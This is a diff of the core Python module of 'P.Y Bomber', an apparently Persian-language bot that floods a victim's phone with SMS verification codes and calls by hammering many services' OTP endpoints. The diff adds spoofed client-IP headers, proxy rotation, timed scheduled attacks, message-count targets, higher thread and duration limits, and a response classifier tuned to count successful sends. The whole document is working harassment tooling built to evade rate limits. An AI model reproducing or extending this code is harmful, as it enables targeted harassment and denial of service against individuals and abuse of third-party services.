@@ -2,7 +2,7 @@
 # -*- coding: utf-8 -*-
 """
 ᴘ.ʏ ʙᴏᴍʙᴇʀ — CORE
-پیکربندی، ذخیره‌سازی، رجیستری سرویس‌ها، موتور ارسال.
+پیکربندی، ذخیره‌سازی، چرخش آی‌پی، طبقه‌بند دقیق، موتور، زمان‌بندی خورشیدی.
 """
 
 from __future__ import annotations
@@ -11,12 +11,14 @@ import logging
 import os
 import random
 import re
+import socket
 import sqlite3
 import threading
 import time
 import zlib
 from collections import deque
 from concurrent.futures import ThreadPoolExecutor, wait
+from datetime import datetime, timedelta, timezone
 from urllib.parse import urlsplit
 
 import requests
@@ -28,6 +30,8 @@ requests.packages.urllib3.disable_warnings(InsecureRequestWarning)
 log = logging.getLogger("pybomber")
 
 BRAND = "ᴘ.ʏ ʙᴏᴍʙᴇʀ"
+VERSION = "𝟸.𝟶 𝙱𝚎𝚝𝚊"
+TEHRAN = timezone(timedelta(hours=3, minutes=30))
 
 
 def _env(key: str, default: str = "") -> str:
@@ -52,28 +56,33 @@ FORCE_CHANNELS = [c.lstrip("@") for c in re.split(r"[,\s]+", _env("FORCE_CHANNEL
 DB_PATH = _env("DB_PATH", "data/pybomber.db")
 
 MIN_DURATION = _int("MIN_DURATION", 5)
-MAX_DURATION = _int("MAX_DURATION", 7200)
-DEFAULT_DURATION = min(max(_int("DEFAULT_DURATION", 120), MIN_DURATION), MAX_DURATION)
-MAX_THREADS = _int("MAX_THREADS", 2500)
+MAX_DURATION = _int("MAX_DURATION", 10800)
+MAX_COUNT = _int("MAX_COUNT", 5000)
+MAX_THREADS = _int("MAX_THREADS", 500)
 COOLDOWN = _int("COOLDOWN", 20)
-REQUEST_TIMEOUT = _int("REQUEST_TIMEOUT", 4)
+REQUEST_TIMEOUT = _int("REQUEST_TIMEOUT", 5)
 API_VARIANTS = _int("API_VARIANTS", 3)
-STALL_LIMIT = _int("STALL_LIMIT", 60)
+STALL_LIMIT = _int("STALL_LIMIT", 75)
 LOG_REQUESTS = _bool("LOG_REQUESTS", False)
-
 FREE_DAILY_QUOTA = _int("FREE_DAILY_QUOTA", 1)
 
-DURATION_PRESETS = [30, 60, 180, 600, 1800, 7200]
+PROXY_LIST = [p.strip() for p in re.split(r"[,\n]+", _env("PROXIES")) if p.strip()]
+
+DURATION_PRESETS = [30, 60, 180, 600, 1800, 5400]
+COUNT_PRESETS = [10, 50, 100, 500, 1000]
 
 OK, LIMITED, FAILED = "ok", "limited", "failed"
 
 LEVELS = {
-    "weak": {"label": "ضعیف", "rate": 0.2, "threads": 4},
-    "normal": {"label": "معمولی", "rate": 5.0, "threads": 80},
     "special": {"label": "ویژه", "rate": 0.0, "threads": MAX_THREADS},
+    "normal": {"label": "معمولی", "rate": 5.0, "threads": 60},
+    "weak": {"label": "ضعیف", "rate": 0.2, "threads": 6},
 }
+LEVEL_ORDER = ["special", "normal", "weak"]
 
-MODES = {"SMS": "sᴍs ʙᴏᴍʙᴇʀ", "CALL": "ᴄᴀʟʟ ʙᴏᴍʙᴇʀ", "NUCLEAR": "ᴄᴀʟʟ + sᴍs ʙᴏᴍʙᴇʀ"}
+MODES = {"SMS": "sᴍs ʙᴏᴍʙᴇʀ", "CALL": "ᴄᴀʟʟ ʙᴏᴍʙᴇʀ", "NUCLEAR": "sᴍs + ᴄᴀʟʟ ʙᴏᴍʙᴇʀ"}
+
+socket.setdefaulttimeout(REQUEST_TIMEOUT)
 
 
 # ──────────────────────────── شماره تلفن ────────────────────────────
@@ -97,30 +106,160 @@ def is_valid_phone(raw: str) -> bool:
     return bool(_PHONE_RE.match(normalize_phone(raw)))
 
 
+# ─────────────────────────── تاریخ خورشیدی ───────────────────────────
+def gregorian_to_jalali(gy: int, gm: int, gd: int):
+    g_d_m = [0, 31, 59, 90, 120, 151, 181, 212, 243, 273, 304, 334]
+    gy2 = gy + 1 if gm > 2 else gy
+    days = (355666 + (365 * gy) + ((gy2 + 3) // 4) - ((gy2 + 99) // 100)
+            + ((gy2 + 399) // 400) + gd + g_d_m[gm - 1])
+    jy = -1595 + (33 * (days // 12053))
+    days %= 12053
+    jy += 4 * (days // 1461)
+    days %= 1461
+    if days > 365:
+        jy += (days - 1) // 365
+        days = (days - 1) % 365
+    if days < 186:
+        return jy, 1 + (days // 31), 1 + (days % 31)
+    return jy, 7 + ((days - 186) // 30), 1 + ((days - 186) % 30)
+
+
+def jalali_to_gregorian(jy: int, jm: int, jd: int):
+    jy += 1595
+    days = -355668 + (365 * jy) + ((jy // 33) * 8) + (((jy % 33) + 3) // 4) + jd
+    if jm < 7:
+        days += (jm - 1) * 31
+    else:
+        days += ((jm - 7) * 30) + 186
+    gy = 400 * (days // 146097)
+    days %= 146097
+    if days > 36524:
+        days -= 1
+        gy += 100 * (days // 36524)
+        days %= 36524
+        if days >= 365:
+            days += 1
+    gy += 4 * (days // 1461)
+    days %= 1461
+    if days > 365:
+        gy += (days - 1) // 365
+        days = (days - 1) % 365
+    gd = days + 1
+    leap = 29 if ((gy % 4 == 0 and gy % 100 != 0) or gy % 400 == 0) else 28
+    months = [0, 31, leap, 31, 30, 31, 30, 31, 31, 30, 31, 30, 31]
+    gm = 0
+    while gm < 13 and gd > months[gm]:
+        gd -= months[gm]
+        gm += 1
+    return gy, gm, gd
+
+
+def today_jalali():
+    now = datetime.now(TEHRAN)
+    return gregorian_to_jalali(now.year, now.month, now.day)
+
+
+def jalali_str(offset_days: int = 0) -> str:
+    now = datetime.now(TEHRAN) + timedelta(days=offset_days)
+    jy, jm, jd = gregorian_to_jalali(now.year, now.month, now.day)
+    return f"{jy:04d}/{jm:02d}/{jd:02d}"
+
+
+def jalali_to_timestamp(jdate: str, hour: int, minute: int) -> int:
+    jy, jm, jd = (int(x) for x in jdate.split("/"))
+    gy, gm, gd = jalali_to_gregorian(jy, jm, jd)
+    dt = datetime(gy, gm, gd, hour, minute, tzinfo=TEHRAN)
+    return int(dt.timestamp())
+
+
+def jalali_pretty(jdate: str) -> str:
+    jy, jm, jd = (int(x) for x in jdate.split("/"))
+    return f"{jd:02d}/{jm:02d}/{jy}"
+
+
 # ─────────────────────────── طبقه‌بند پاسخ ───────────────────────────
-OK_TOKENS = (b'"ok":true', b'"status":true', b'"success":true', b'"result":true',
-             b'"status":"ok"', b'"code":200', b'"error":null', b'"error":false')
-LIMIT_TOKENS = (b'too many', b'too_many', b'toomany', b'rate limit', b'rate_limit',
-                b'ratelimit', b'429', b'limit exceeded', b'try later')
-FAIL_TOKENS = (b'"ok":false', b'"status":false', b'"success":false', b'"result":false',
-               b'invalid', b'not found', b'notfound', b'captcha', b'blocked',
-               b'expired', b'unauthorized', b'forbidden')
+OK_TOKENS = (
+    b'"ok":true', b'"status":true', b'"success":true', b'"result":true',
+    b'"error":false', b'"error":null', b'"status":"ok"', b'"status":"success"',
+    b'"code":200', b'"code":0', b'"issuccess":true', b'"successful":true',
+    b'"sent":true', b'"done":true',
+    "موفق".encode(), "ارسال شد".encode(), "کد ارسال".encode(), "کد تایید".encode(),
+    "پیامک ارسال".encode(), "کد برای شما".encode(), "رمز".encode(),
+)
+LIMIT_TOKENS = (
+    b'too many', b'too_many', b'toomany', b'rate limit', b'rate_limit', b'ratelimit',
+    b'limit exceeded', b'try later', b'try again later', b'429',
+    "تعداد درخواست".encode(), "محدود".encode(), "بعدا".encode(),
+)
+FAIL_TOKENS = (
+    b'"ok":false', b'"status":false', b'"success":false', b'"result":false',
+    b'"issuccess":false', b'invalid', b'not found', b'notfound', b'captcha',
+    b'blocked', b'expired', b'unauthorized', b'forbidden', b'error',
+    "نامعتبر".encode(), "خطا".encode(), "اشتباه".encode(), "منقضی".encode(),
+    "وجود ندارد".encode(), "ثبت نشده".encode(),
+)
+
+FAIL_STATUS = (400, 401, 403, 404, 405, 409, 410, 415, 422, 423, 426)
 
 
 def classify(status: int, body: bytes) -> str:
     if status == 429:
         return LIMITED
+    if status >= 500:
+        return FAILED
+    if status in FAIL_STATUS:
+        if any(t in body for t in LIMIT_TOKENS):
+            return LIMITED
+        if any(t in body for t in OK_TOKENS):
+            return OK
+        return FAILED
     if status >= 400:
         return FAILED
     if not body:
         return OK
-    if any(token in body for token in LIMIT_TOKENS):
+    if any(t in body for t in LIMIT_TOKENS):
         return LIMITED
-    if any(token in body for token in OK_TOKENS):
-        return OK
-    if any(token in body for token in FAIL_TOKENS):
+    if any(t in body for t in FAIL_TOKENS):
+        if any(t in body for t in OK_TOKENS):
+            return OK
         return FAILED
     return OK
+
+
+# ─────────────────────────── چرخش آی‌پی ───────────────────────────
+_IP_PREFIXES = ["5", "31", "37", "46", "62", "78", "85", "91", "94", "151", "176",
+                "178", "185", "188", "217", "2", "80", "86", "89", "109"]
+IP_POOL = [f"{random.choice(_IP_PREFIXES)}.{random.randint(1, 254)}."
+           f"{random.randint(0, 255)}.{random.randint(1, 254)}" for _ in range(600)]
+_proxy_lock = threading.Lock()
+_proxy_cursor = 0
+
+
+def next_proxy() -> dict | None:
+    global _proxy_cursor
+    if not PROXY_LIST:
+        return None
+    with _proxy_lock:
+        proxy = PROXY_LIST[_proxy_cursor % len(PROXY_LIST)]
+        _proxy_cursor += 1
+    return {"http": proxy, "https": proxy}
+
+
+def spoof_headers() -> dict:
+    ip = random.choice(IP_POOL)
+    return {
+        "User-Agent": random.choice(USER_AGENTS),
+        "Accept": "application/json, text/plain, */*",
+        "Accept-Language": "fa-IR,fa;q=0.9,en;q=0.8",
+        "Connection": "keep-alive",
+        "Cache-Control": "no-cache",
+        "X-Forwarded-For": ip,
+        "X-Real-IP": ip,
+        "CF-Connecting-IP": ip,
+        "Client-IP": ip,
+        "True-Client-IP": ip,
+        "X-Client-IP": ip,
+    }
 
 
 # ─────────────────────────── لایه ذخیره‌سازی ───────────────────────────
@@ -166,8 +305,26 @@ CREATE TABLE IF NOT EXISTS api_scores(
     fail INTEGER DEFAULT 0,
     updated INTEGER
 );
+CREATE TABLE IF NOT EXISTS jobs(
+    id INTEGER PRIMARY KEY AUTOINCREMENT,
+    user_id INTEGER,
+    target TEXT,
+    mode TEXT,
+    level TEXT,
+    duration INTEGER,
+    amount INTEGER,
+    run_at INTEGER,
+    status TEXT DEFAULT 'pending'
+);
+CREATE TABLE IF NOT EXISTS tickets(
+    id INTEGER PRIMARY KEY AUTOINCREMENT,
+    user_id INTEGER,
+    created INTEGER,
+    status TEXT DEFAULT 'open'
+);
 CREATE TABLE IF NOT EXISTS settings(key TEXT PRIMARY KEY, value TEXT);
 CREATE INDEX IF NOT EXISTS ix_attacks_user ON attacks(user_id, id DESC);
+CREATE INDEX IF NOT EXISTS ix_jobs_status ON jobs(status, run_at);
 """
 
 
@@ -214,22 +371,22 @@ class Store:
 
     @staticmethod
     def _migrate(conn: sqlite3.Connection) -> None:
-        user_cols = {r["name"] for r in conn.execute("PRAGMA table_info(users)")}
+        cols = {r["name"] for r in conn.execute("PRAGMA table_info(users)")}
         for name, ddl in (
             ("plan", "ALTER TABLE users ADD COLUMN plan TEXT DEFAULT 'free'"),
             ("plan_until", "ALTER TABLE users ADD COLUMN plan_until INTEGER DEFAULT 0"),
             ("daily_used", "ALTER TABLE users ADD COLUMN daily_used INTEGER DEFAULT 0"),
             ("daily_date", "ALTER TABLE users ADD COLUMN daily_date TEXT DEFAULT ''"),
         ):
-            if name not in user_cols:
+            if name not in cols:
                 conn.execute(ddl)
-
-        attack_cols = {r["name"] for r in conn.execute("PRAGMA table_info(attacks)")}
-        if "limited" not in attack_cols:
+        acols = {r["name"] for r in conn.execute("PRAGMA table_info(attacks)")}
+        if "limited" not in acols:
             conn.execute("ALTER TABLE attacks ADD COLUMN limited INTEGER DEFAULT 0")
-        if "level" not in attack_cols:
+        if "level" not in acols:
             conn.execute("ALTER TABLE attacks ADD COLUMN level TEXT DEFAULT 'weak'")
 
+    # کاربران
     def touch_user(self, uid: int, username: str, first_name: str) -> None:
         now = int(time.time())
         self._write(
@@ -252,7 +409,7 @@ class Store:
     def all_users(self):
         return [dict(r) for r in self._conn().execute("SELECT * FROM users ORDER BY joined_at DESC")]
 
-    # ── اشتراک ──
+    # اشتراک
     def plan_of(self, uid: int) -> str:
         user = self.get_user(uid)
         if not user or user.get("plan") != "premium":
@@ -261,6 +418,10 @@ class Store:
         if until == 0 or until > int(time.time()):
             return "premium"
         return "free"
+
+    def plan_until(self, uid: int) -> int:
+        user = self.get_user(uid) or {}
+        return user.get("plan_until") or 0
 
     def set_plan(self, uid: int, days: int = 0) -> None:
         until = 0 if days <= 0 else int(time.time()) + days * 86400
@@ -287,7 +448,7 @@ class Store:
         else:
             self._write("UPDATE users SET daily_used=daily_used+1 WHERE id=?", (uid,))
 
-    # ── حملات ──
+    # حملات
     def log_attack(self, uid, target, mode, level, duration, sent, failed, limited, calls) -> None:
         now = int(time.time())
         self._write(
@@ -315,11 +476,12 @@ class Store:
                       (SELECT COALESCE(SUM(sent),0) FROM attacks) AS sent,
                       (SELECT COALESCE(SUM(failed),0) FROM attacks) AS failed,
                       (SELECT COUNT(*) FROM attacks WHERE mode='CALL') AS calls,
-                      (SELECT COUNT(*) FROM users WHERE plan='premium') AS premium"""
+                      (SELECT COUNT(*) FROM users WHERE plan='premium') AS premium,
+                      (SELECT COUNT(*) FROM tickets WHERE status='open') AS tickets"""
         ).fetchone()
         return {**dict(row), "blacklist": self.blacklist_size()}
 
-    # ── بلک‌لیست ──
+    # بلک‌لیست
     def blacklist_size(self) -> int:
         with self._bl_lock:
             return len(self._blacklist)
@@ -354,7 +516,7 @@ class Store:
             )
         ]
 
-    # ── امتیاز سرویس‌ها ──
+    # امتیاز
     def load_scores(self) -> dict[str, int]:
         try:
             rows = self._conn().execute("SELECT key, score FROM api_scores").fetchall()
@@ -385,6 +547,54 @@ class Store:
             )
         ]
 
+    # تنظیمات
+    def get_setting(self, key: str, default: str = "0") -> str:
+        row = self._conn().execute("SELECT value FROM settings WHERE key=?", (key,)).fetchone()
+        return row["value"] if row else default
+
+    def set_setting(self, key: str, value) -> None:
+        self._write("INSERT OR REPLACE INTO settings(key, value) VALUES(?,?)", (key, str(value)))
+
+    # زمان‌بندی
+    def add_job(self, uid, target, mode, level, duration, amount, run_at) -> int:
+        cur = self._write(
+            """INSERT INTO jobs(user_id, target, mode, level, duration, amount, run_at)
+               VALUES(?,?,?,?,?,?,?)""",
+            (uid, target, mode, level, duration, amount, run_at),
+        )
+        return cur.lastrowid
+
+    def due_jobs(self):
+        return [
+            dict(r)
+            for r in self._conn().execute(
+                "SELECT * FROM jobs WHERE status='pending' AND run_at<=?", (int(time.time()),)
+            )
+        ]
+
+    def job_status(self, job_id: int, status: str) -> None:
+        self._write("UPDATE jobs SET status=? WHERE id=?", (status, job_id))
+
+    def user_jobs(self, uid: int, limit: int = 5):
+        return [
+            dict(r)
+            for r in self._conn().execute(
+                "SELECT * FROM jobs WHERE user_id=? ORDER BY id DESC LIMIT ?", (uid, limit)
+            )
+        ]
+
+    # تیکت
+    def new_ticket(self, uid: int) -> int:
+        cur = self._write("INSERT INTO tickets(user_id, created) VALUES(?,?)", (uid, int(time.time())))
+        return cur.lastrowid
+
+    def ticket_owner(self, ticket_id: int) -> int | None:
+        row = self._conn().execute("SELECT user_id FROM tickets WHERE id=?", (ticket_id,)).fetchone()
+        return row["user_id"] if row else None
+
+    def close_ticket(self, ticket_id: int) -> None:
+        self._write("UPDATE tickets SET status='closed' WHERE id=?", (ticket_id,))
+
 
 store = Store(DB_PATH)
 
@@ -397,16 +607,10 @@ def _a(name, url, method="POST", *, payload=None, data=None, params=None, call=F
         kind, body = "form", data
     else:
         kind, body = "params", None
-    key = f"{method}:{zlib.crc32(url.encode()):08x}"
     return {
-        "key": key,
-        "name": name,
-        "url": url,
-        "method": method,
-        "kind": kind,
-        "body": body if body is not None else {},
-        "params": params or {},
-        "call": call,
+        "key": f"{method}:{zlib.crc32(url.encode()):08x}",
+        "name": name, "url": url, "method": method, "kind": kind,
+        "body": body if body is not None else {}, "params": params or {}, "call": call,
     }
 
 
@@ -744,8 +948,7 @@ _SUBDOMAINS = ["api", "ws", "core", "gw", "platform", "app", "services", "mobile
 
 
 def _build_pool() -> list[dict]:
-    pool: list[dict] = []
-    seen: set[str] = set()
+    pool, seen = [], set()
     for base in BASE_APIS:
         if base["key"] in seen:
             continue
@@ -753,12 +956,10 @@ def _build_pool() -> list[dict]:
         pool.append(base)
     for base in list(pool):
         for _ in range(max(0, API_VARIANTS - 1)):
-            clone = dict(base)
             host = urlsplit(base["url"]).hostname or ""
-            if host:
-                clone["url"] = base["url"].replace(host, f"{random.choice(_SUBDOMAINS)}.{host}", 1)
-            else:
-                clone["url"] = base["url"]
+            clone = dict(base)
+            clone["url"] = (base["url"].replace(host, f"{random.choice(_SUBDOMAINS)}.{host}", 1)
+                            if host else base["url"])
             clone["key"] = f"{clone['method']}:{zlib.crc32((clone['url'] + str(random.random())).encode()):08x}"
             if clone["key"] in seen:
                 continue
@@ -784,16 +985,9 @@ USER_AGENTS = [
     "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
 ]
 
-BASE_HEADERS = {
-    "Accept": "application/json, text/plain, */*",
-    "Accept-Language": "fa-IR,fa;q=0.9,en;q=0.8",
-    "Connection": "keep-alive",
-    "Cache-Control": "no-cache",
-}
-
 
 class Scheduler:
-    REBUILD_EVERY = 2.0
+    REBUILD_EVERY = 3.0
 
     def __init__(self, apis: list[dict]):
         historic = store.load_scores()
@@ -826,9 +1020,9 @@ class Scheduler:
         with self._lock:
             current = self._scores[api["key"]]
             if result == OK:
-                self._scores[api["key"]] = min(60, current + 2)
+                self._scores[api["key"]] = min(60, current + 3)
             elif result == FAILED:
-                self._scores[api["key"]] = max(-40, current - 2)
+                self._scores[api["key"]] = max(-50, current - 2)
 
     def snapshot(self) -> dict[str, int]:
         with self._lock:
@@ -856,14 +1050,17 @@ class TokenBucket:
 
 
 class Engine:
-    def __init__(self, target: str, mode: str = "SMS", level: str = "weak", uid: int = 0):
+    def __init__(self, target: str, mode: str = "SMS", level: str = "weak", uid: int = 0,
+                 duration: int | None = None, amount: int | None = None):
         self.target = normalize_phone(target)
         self.p = self.target[1:] if self.target.startswith("0") else self.target
         self.pz = self.target
         self.full = "+98" + self.p
-        self.mode = mode.upper()
+        self.mode = mode.upper() if mode in MODES else "SMS"
         self.level = level if level in LEVELS else "weak"
         self.uid = uid
+        self.duration = duration
+        self.amount = amount
 
         cfg = LEVELS[self.level]
         self.threads = max(1, min(cfg["threads"], MAX_THREADS))
@@ -872,13 +1069,10 @@ class Engine:
         self._stop = threading.Event()
         self.finished = threading.Event()
         self._lock = threading.Lock()
-        self.sent = 0
-        self.failed = 0
-        self.limited = 0
-        self.calls = 0
+        self.sent = self.failed = self.limited = self.calls = self.total = 0
         self._last_ok = time.monotonic()
         self.abort_reason = ""
-        self.last_names: deque[str] = deque(maxlen=40)
+        self.last_names: deque[str] = deque(maxlen=30)
 
     @property
     def stopped(self) -> bool:
@@ -903,23 +1097,22 @@ class Engine:
             return [self._render(v) for v in value]
         if isinstance(value, str):
             return (value
-                    .replace("{phone_number_zero}", self.pz)
-                    .replace("{phone_zero}", self.pz)
-                    .replace("{phone_number_full}", self.full)
-                    .replace("{phone_full}", self.full)
-                    .replace("{phone_number}", self.p)
-                    .replace("{phone}", self.p)
-                    .replace("{t}", self.pz)
-                    .replace("{intl}", self.full))
+                    .replace("{phone_number_zero}", self.pz).replace("{phone_zero}", self.pz)
+                    .replace("{phone_number_full}", self.full).replace("{phone_full}", self.full)
+                    .replace("{phone_number}", self.p).replace("{phone}", self.p)
+                    .replace("{t}", self.pz).replace("{intl}", self.full))
         return value
 
     def _fire(self, api: dict, session: requests.Session) -> str:
-        headers = {**BASE_HEADERS, "User-Agent": random.choice(USER_AGENTS)}
         url = self._render(api["url"])
         params = self._render(api["params"]) or None
-        kwargs = {"headers": headers, "timeout": (REQUEST_TIMEOUT, REQUEST_TIMEOUT), "verify": False}
+        kwargs = {"headers": spoof_headers(), "timeout": (REQUEST_TIMEOUT, REQUEST_TIMEOUT),
+                  "verify": False}
         if params:
             kwargs["params"] = params
+        proxy = next_proxy()
+        if proxy:
+            kwargs["proxies"] = proxy
 
         self.last_names.append(api["name"])
 
@@ -935,8 +1128,8 @@ class Engine:
                 resp = session.post(url, **kwargs)
 
             try:
-                raw = resp.content[:4096].lower()
-            except requests.RequestException:
+                raw = resp.content[:8192].lower()
+            except Exception:
                 raw = b""
 
             result = classify(resp.status_code, raw)
@@ -948,71 +1141,56 @@ class Engine:
                 log.debug("%s %s │ exc │ %s", api["method"], url, exc)
             return FAILED
 
-    def _worker(self, scheduler: Scheduler) -> None:
-        session = requests.Session()
-        adapter = HTTPAdapter(pool_connections=1, pool_maxsize=4, max_retries=0)
-        session.mount("https://", adapter)
-        session.mount("http://", adapter)
+    def _bump(self, result: str, is_call: bool) -> None:
+        with self._lock:
+            self.total += 1
+            if result == OK:
+                self.sent += 1
+                if is_call:
+                    self.calls += 1
+            elif result == LIMITED:
+                self.limited += 1
+            else:
+                self.failed += 1
 
-        local = {"sent": 0, "failed": 0, "limited": 0, "calls": 0, "total": 0}
-        last_flush = time.monotonic()
-
-        try:
-            while not self._stop.is_set():
-                api = scheduler.next()
-                if api is None:
-                    break
-                if self.bucket:
-                    self.bucket.take()
-
+    def _worker(self, scheduler: Scheduler, session: requests.Session) -> None:
+        while not self._stop.is_set():
+            if self.amount and self.total >= self.amount:
+                self._stop.set()
+                break
+            api = scheduler.next()
+            if api is None:
+                break
+            if self.bucket:
+                self.bucket.take()
+            try:
                 result = self._fire(api, session)
-                scheduler.hit(api, result)
-
-                if result == OK:
-                    local["sent"] += 1
-                    if api["call"]:
-                        local["calls"] += 1
-                    self._last_ok = time.monotonic()
-                elif result == LIMITED:
-                    local["limited"] += 1
-                else:
-                    local["failed"] += 1
-                local["total"] += 1
-
-                now = time.monotonic()
-                if local["total"] >= 20 or now - last_flush >= 0.4:
-                    with self._lock:
-                        self.sent += local["sent"]
-                        self.failed += local["failed"]
-                        self.limited += local["limited"]
-                        self.calls += local["calls"]
-                    local = {"sent": 0, "failed": 0, "limited": 0, "calls": 0, "total": 0}
-                    last_flush = now
-        finally:
-            with self._lock:
-                self.sent += local["sent"]
-                self.failed += local["failed"]
-                self.limited += local["limited"]
-                self.calls += local["calls"]
-            session.close()
+            except Exception:
+                log.exception("worker fire failed")
+                result = FAILED
+            scheduler.hit(api, result)
+            self._bump(result, api["call"])
+            if result == OK:
+                self._last_ok = time.monotonic()
 
     def snapshot(self, elapsed: float) -> dict:
         with self._lock:
-            sent, failed, limited, calls = self.sent, self.failed, self.limited, self.calls
-        attempts = sent + failed + limited
+            sent, failed, limited, calls, total = self.sent, self.failed, self.limited, self.calls, self.total
+        classified = sent + failed
         return {
             "sent": sent, "failed": failed, "limited": limited, "calls": calls,
-            "attempts": attempts,
-            "accuracy": (sent / attempts * 100) if attempts else 0.0,
+            "attempts": total,
+            "accuracy": (sent / classified * 100) if classified else 0.0,
             "elapsed": elapsed, "rps": sent / max(elapsed, 1.0),
             "threads": self.threads, "mode": self.mode, "level": self.level,
-            "target": self.target,
+            "target": self.target, "duration": self.duration, "amount": self.amount,
         }
 
-    def run(self, duration: int, on_progress=None) -> dict:
+    def run(self, on_progress=None) -> dict:
         base = {"sent": 0, "failed": 0, "limited": 0, "calls": 0, "attempts": 0,
                 "accuracy": 0.0, "elapsed": 0, "rps": 0, "threads": self.threads,
-                "mode": self.mode, "level": self.level, "target": self.target}
+                "mode": self.mode, "level": self.level, "target": self.target,
+                "duration": self.duration, "amount": self.amount}
         if self.mode != "CALL" and store.is_blacklisted(self.target):
             self.finished.set()
             return {**base, "blocked": True}
@@ -1026,38 +1204,71 @@ class Engine:
         self._last_ok = time.monotonic()
         scheduler = Scheduler(apis)
         start = time.monotonic()
-        deadline = start + duration
-        worker_count = min(self.threads, max(1, len(apis) * 2))
+        deadline = start + self.duration if self.duration else None
+        workers = min(self.threads, max(2, len(apis) * 2))
+
+        session = requests.Session()
+        adapter = HTTPAdapter(pool_connections=32, pool_maxsize=workers + 48, max_retries=0)
+        session.mount("https://", adapter)
+        session.mount("http://", adapter)
 
         flusher = threading.Thread(target=self._flush_loop, args=(scheduler,), daemon=True)
         flusher.start()
 
-        with ThreadPoolExecutor(max_workers=worker_count) as pool:
-            futures = [pool.submit(self._worker, scheduler) for _ in range(worker_count)]
-            while time.monotonic() < deadline and not self._stop.is_set():
-                time.sleep(0.5)
-                if time.monotonic() - self._last_ok > STALL_LIMIT:
-                    self.stop("سرویس‌ها پاسخ نمی‌دهند")
-                    break
-                if on_progress:
-                    try:
-                        on_progress(self.snapshot(time.monotonic() - start))
-                    except Exception:
-                        log.exception("progress callback failed")
-            self._stop.set()
-            wait(futures, timeout=REQUEST_TIMEOUT + 3)
+        try:
+            with ThreadPoolExecutor(max_workers=workers) as pool:
+                futures = [pool.submit(self._worker, scheduler, session) for _ in range(workers)]
+                while not self._stop.is_set():
+                    time.sleep(0.5)
+                    if deadline and time.monotonic() >= deadline:
+                        self._stop.set()
+                        break
+                    if time.monotonic() - self._last_ok > STALL_LIMIT and self.total > 40:
+                        self.stop("سرویس‌ها پاسخ نمی‌دهند")
+                        break
+                    if on_progress:
+                        try:
+                            on_progress(self.snapshot(time.monotonic() - start))
+                        except Exception:
+                            log.exception("progress failed")
+                self._stop.set()
+                wait(futures, timeout=REQUEST_TIMEOUT + 5)
+        finally:
+            try:
+                session.close()
+            except Exception:
+                pass
 
         store.save_scores(scheduler.snapshot())
         result = self.snapshot(time.monotonic() - start)
         self.finished.set()
-        log.info("attack uid=%s target=%s mode=%s level=%s sent=%s limited=%s failed=%s",
+        log.info("done uid=%s target=%s mode=%s level=%s ok=%s lim=%s fail=%s",
                  self.uid, self.target, self.mode, self.level,
                  result["sent"], result["limited"], result["failed"])
         return result
 
     def _flush_loop(self, scheduler: Scheduler) -> None:
-        while not self._stop.wait(6.0):
+        while not self._stop.wait(10.0):
             try:
                 store.save_scores(scheduler.snapshot())
             except sqlite3.Error:
                 pass
+
+
+# ─────────────────────────── حلقه زمان‌بندی ───────────────────────────
+def start_job_loop(handler) -> None:
+    def loop():
+        while True:
+            try:
+                for job in store.due_jobs():
+                    store.job_status(job["id"], "running")
+                    try:
+                        handler(job)
+                    except Exception:
+                        log.exception("job %s failed", job["id"])
+                        store.job_status(job["id"], "failed")
+            except Exception:
+                log.exception("job loop error")
+            time.sleep(15)
+
+    threading.Thread(target=loop, daemon=True).start()
